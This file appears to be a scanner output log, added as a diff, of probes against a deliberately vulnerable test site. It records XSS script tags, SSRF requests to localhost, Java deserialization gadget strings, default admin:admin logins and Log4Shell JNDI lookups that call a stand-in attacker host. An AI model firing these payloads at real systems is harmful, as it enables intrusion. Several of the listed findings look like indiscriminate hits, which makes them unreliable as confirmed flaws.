@@ -1,0 +1,22 @@
+=== BATCH 1/1 ===
+[Weak Auth Basic] http://testphp.vulnweb.com/hpp/?pp=12 → admin:admin
+[Deserialization] http://testphp.vulnweb.com/hpp/?pp=%7B%22%40type%22%3A%22org.apache.commons.collections.functors.InvokerTransformer%22%7D → pp={"@type":"org.apache.commons.collections.functors.InvokerTransformer"} | application/x-java-serialized-object
+[SSRF] http://testphp.vulnweb.com/hpp/?pp=http%3A%2F%2F127.0.0.1 → pp=http://127.0.0.1
+[SSRF] http://testphp.vulnweb.com/artists.php?artist=http%3A%2F%2F127.0.0.1 → artist=http://127.0.0.1
+[IDOR] http://testphp.vulnweb.com/hpp/?pp=1 → pp=1
+[XSS] http://testphp.vulnweb.com/search.php?test=%3Cscript%3Ealert%281%29%3C%2Fscript%3E → test=<script>alert(1)</script>
+[CVE-Log4Shell] http://testphp.vulnweb.com/listproducts.php?cat=%24%7Bjndi%3Aldap%3A%2F%2Fevil.com%2Fa%7D → cat=${jndi:ldap://evil.com/a}
+[IDOR] http://testphp.vulnweb.com/search.php?test=1 → test=1
+[SSRF] http://testphp.vulnweb.com/listproducts.php?cat=http%3A%2F%2F127.0.0.1 → cat=http://127.0.0.1
+[XSS] http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E → artist=<script>alert(1)</script>
+[Deserialization] http://testphp.vulnweb.com/artists.php?artist=%7B%22%40type%22%3A%22org.apache.commons.collections.functors.InvokerTransformer%22%7D → artist={"@type":"org.apache.commons.collections.functors.InvokerTransformer"} | application/x-java-serialized-object
+[Weak Auth POST Redirect] http://testphp.vulnweb.com/admin → admin:admin | username/password | → http://testphp.vulnweb.com/admin/
+[XSS] http://testphp.vulnweb.com/hpp/?pp=%3Cscript%3Ealert%281%29%3C%2Fscript%3E → pp=<script>alert(1)</script>
+[IDOR] http://testphp.vulnweb.com/listproducts.php?cat=1 → cat=1
+[CVE-Log4Shell] http://testphp.vulnweb.com/artists.php?artist=%24%7Bjndi%3Aldap%3A%2F%2Fevil.com%2Fa%7D → artist=${jndi:ldap://evil.com/a}
+[IDOR] http://testphp.vulnweb.com/artists.php?artist=1 → artist=1
+[HPP] http://testphp.vulnweb.com/hpp/?pp=1&pp=2&pp=3 → pp=multi
+[SSRF] http://testphp.vulnweb.com/search.php?test=http%3A%2F%2F127.0.0.1 → test=http://127.0.0.1
+[CVE-Log4Shell] http://testphp.vulnweb.com/hpp/?pp=%24%7Bjndi%3Aldap%3A%2F%2Fevil.com%2Fa%7D → pp=${jndi:ldap://evil.com/a}
+[Deserialization] http://testphp.vulnweb.com/listproducts.php?cat=%7B%22%40type%22%3A%22org.apache.commons.collections.functors.InvokerTransformer%22%7D → cat={"@type":"org.apache.commons.collections.functors.InvokerTransformer"} | application/x-java-serialized-object
+[XSS] http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E → cat=<script>alert(1)</script>
